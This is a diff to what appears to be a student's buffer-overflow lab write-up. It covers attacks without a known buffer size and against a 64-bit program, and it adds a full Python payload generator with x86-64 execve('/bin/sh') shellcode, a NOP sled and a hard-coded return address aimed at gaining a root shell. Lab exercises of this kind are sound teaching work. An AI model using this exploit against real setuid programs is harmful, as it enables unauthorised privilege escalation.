@@ -105,7 +105,7 @@ First we have to find  out the difference b/w ebp and buffer using  the debugger
 
 • After running  "stack-L1" with the "badfile" as input, it appears that the exploit was successful.  gained root privileges, as indicated by the "id" command output
 
-# Task-4
+# TASK-4
 
 ## Launching Attack without Knowing Buffer Size (Level 2)
 
@@ -114,6 +114,48 @@ First we have to find  out the difference b/w ebp and buffer using  the debugger
 ![image](https://github.com/udayk01/Secure_Coding/assets/52235763/4564c373-14d1-463a-b24a-f3fd35bd3255)
 
 Rather than placing the shellcode at the start, we put it at the end of the malicious file and aim to manipulate the return address. We don't know the exact buffer size, which is typically 100-200 bytes, so we use a for loop to scatter multiple return addresses throughout the buffer. This increases the chances of hitting the correct return address, redirecting program execution to a NOP sled or shellcode and exploiting the vulnerability.
+
+# TASK-5
+
+## Launching Attack on 64-bit Program (Level 3)
+
+![image](https://github.com/udayk01/Secure_Coding/assets/52235763/ab6b8b14-d700-435d-a73b-32e915b475ff)
+
+```
+#!/usr/bin/python3
+import sys
+
+# Replace this with the actual shellcode
+shellcode = (
+    b"\x90\x90\x90\x90" + 
+    b"\x48\x31\xd2\x52\x48\xb8\x2f\x62\x69\x6e"
+    b"\x2f\x2f\x73\x68\x50\x48\x89\xe7\x52\x57"
+    b"\x48\x89\xe6\x48\x31\xc0\xb0\x3b\x0f\x05"
+)
+#  replace with your shellcode
+
+# Fill the content with NOP's
+content = bytearray(0x90 for i in range(517))
+
+# Put the shellcode somewhere in the payload
+start = 100 # Adjust this to the desired position in the payload
+content[start:start + len(shellcode)] = shellcode
+
+# Decide the return address value and put it somewhere in the payload
+ret = 0x7fffffffd8c0   # Replace with the actual target return address
+offset = 216 # Adjust this to the desired offset within the payload
+L = 8  # Use 4 for 32-bit address and 8 for 64-bit address
+
+# Convert the return address to bytes and write it to the payload
+content[offset:offset + L] = ret.to_bytes(L, byteorder='little')
+
+# Print the payload
+sys.stdout.buffer.write(content)
+```
+
+![image](https://github.com/udayk01/Secure_Coding/assets/52235763/bb867e06-0724-46ca-8c7a-1ba4e4b24da6)
+
+
 
 
 
